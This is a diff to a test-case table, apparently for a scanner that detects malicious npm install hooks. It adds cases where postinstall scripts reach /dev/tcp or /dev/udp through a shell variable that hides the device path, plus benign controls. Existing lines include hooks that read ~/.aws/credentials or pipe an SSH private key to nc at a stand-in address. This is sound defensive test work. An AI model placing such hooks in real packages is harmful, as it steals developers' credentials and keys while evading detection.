@@ -123,6 +123,19 @@ CASES = {
     "aws_credentials_read": pkg({"postinstall": "node x.js < ~/.aws/credentials > /dev/null"},
                                 {"x.js": "console.log(1);\n"}),
     "ssh_key_to_stdout_piped_to_nc": pkg({"postinstall": "cat ~/.ssh/id_rsa > /dev/stdout | nc 192.0.2.1 80"}),
+    # install hook redirects to a /dev/tcp or /dev/udp path whose /dev prefix comes from a
+    # shell variable, so the hook text never holds the literal device path (#424)
+    "devtcp_var_redirect": pkg({"postinstall": "D=/dev; node x.js > $D/tcp/192.0.2.1/80"},
+                               {"x.js": "console.log(1);\n"}),
+    "devudp_braced_var_redirect": pkg({"postinstall": "D=/dev; node x.js > ${D}/udp/192.0.2.1/53"},
+                                      {"x.js": "console.log(1);\n"}),
+    "devtcp_var_input_redirect": pkg({"postinstall": "D=/dev; node x.js < $D/tcp/192.0.2.1/80"},
+                                     {"x.js": "console.log(1);\n"}),
+    # controls: a variable path whose segment only starts with tcp/udp is an ordinary file
+    "control_var_tcp_report_file": pkg({"postinstall": "node x.js > $OUT/tcp-report.txt"},
+                                       {"x.js": "console.log(1);\n"}),
+    "control_braced_var_tcpdump_log": pkg({"postinstall": "node x.js > ${DIR}/tcpdump.log"},
+                                          {"x.js": "console.log(1);\n"}),
     # allowlist: config values iterated without naming the key
     "allowlist_values_iter": pkg({"build": "vite build"}, {
         "config.json": json.dumps({"server": {"allowedHosts": ["abc.ngrok-free.app"]}}),
